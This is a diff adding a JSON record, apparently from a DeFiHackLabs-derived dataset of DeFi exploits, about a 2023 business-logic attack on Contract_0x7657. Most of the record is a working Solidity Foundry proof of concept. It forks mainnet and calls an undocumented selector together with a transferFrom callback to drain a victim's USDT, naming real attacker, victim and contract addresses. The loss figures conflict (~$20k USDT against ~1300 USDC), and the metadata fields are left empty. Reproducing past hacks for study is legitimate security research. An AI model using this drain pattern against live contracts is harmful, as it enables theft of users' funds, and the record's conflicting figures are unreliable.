@@ -1,0 +1,28 @@
+{
+  "id": "defihack_20230619_contract_0x7657",
+  "slug": "contract0x7657_businesslogic",
+  "vuln_type": "Business Logic",
+  "protocol_name": "Contract_0x7657",
+  "attack_date": "2023-06-19",
+  "tags": [
+    "DeFiHackLabs",
+    "defihacklabs",
+    "real-attack",
+    "solidity"
+  ],
+  "attack_primitives": [],
+  "aliases": [],
+  "description": "Contract_0x7657 - Business Logic - Lost: ~$20k $USDT - Lost: ~$20k $USDT",
+  "poc_template": "// SPDX-License-Identifier: UNLICENSED\npragma solidity ^0.8.10;\n\n// @KeyInfo - Total Lost : ~1300 $USDC\n// Attacker : https://etherscan.io/address/0x015d0b51d0a65ad11cf4425de2ec86a7b320db3f\n// Attack Contract : https://etherscan.io/address/0xfe2011dad32ad6dfd128e55490c0fd999f3d2221\n// Vulnerable Contract : https://etherscan.io/address/0x76577603f99eae8320f70b410a350a83d744cb77\n// Attack Tx : https://etherscan.io/tx/0x74279a131dccd6479378b3454ea189a6ce350cce51de47d81a0ef23db1b134d5\n\nimport \"forge-std/Test.sol\";\nimport \"./../interface.sol\";\n\ninterface IDPPAdvanced {\n    function flashLoan(uint256 baseAmount, uint256 quoteAmount, address assetTo, bytes calldata data) external;\n}\n\ninterface IUSDTinterface {\n    function transferFrom(address from, address to, uint256 amount) external returns (bool);\n    function approve(address _spender, uint256 _value) external;\n    function balanceOf(\n        address owner\n    ) external view returns (uint256);\n    function transfer(address _to, uint256 _value) external;\n}\n\ncontract ContractTest is Test {\n    IUSDTinterface USDT = IUSDTinterface(0xdAC17F958D2ee523a2206206994597C13D831ec7);\n    address Contract_addr = 0x76577603F99EAe8320F70B410a350a83D744CB77;\n    address Victim = 0x637b935CbA030Aeb876eae07Aa7FF637166de4D6;\n\n    function setUp() public {\n        vm.createSelectFork(\"mainnet\", 17_511_178 - 1);\n        vm.label(address(USDT), \"USDT\");\n        vm.label(address(Contract_addr), \"Contract_addr\");\n        vm.label(address(Victim), \"Victim\");\n    }\n\n    function testExploit() public {\n        emit log_named_decimal_uint(\"Attacker USDT balance before attack\", USDT.balanceOf(address(this)), 6);\n        uint256 Victim_balance = USDT.balanceOf(address(Victim));\n        (bool success, bytes memory data) =\n            Contract_addr.call(abi.encodeWithSelector(bytes4(0x0a8fe064), address(this), Victim, 0, Victim_balance, 1));\n        emit log_named_decimal_uint(\"Attacker USDT balance before attack\", USDT.balanceOf(address(this)), 6);\n    }\n\n    function Sell(uint256 _snipeID, uint256 _sellPercentage) external payable returns (bool) {\n        address(USDT).call(abi.encodeWithSelector(bytes4(0x23b872dd), Contract_addr, address(this), _snipeID));\n        return false;\n    }\n\n    fallback() external payable {}\n    receive() external payable {}\n}\n",
+  "metadata": {
+    "attacker": "",
+    "attack_contract": "",
+    "victim_contract": "",
+    "attack_tx": "",
+    "references": [],
+    "sol_path": "src/test/2023-06/Contract_0x7657_exp.sol",
+    "source_repo": "DeFiHackLabs",
+    "is_unlisted": false,
+    "lost_amount": "~$20k $USDT"
+  }
+}
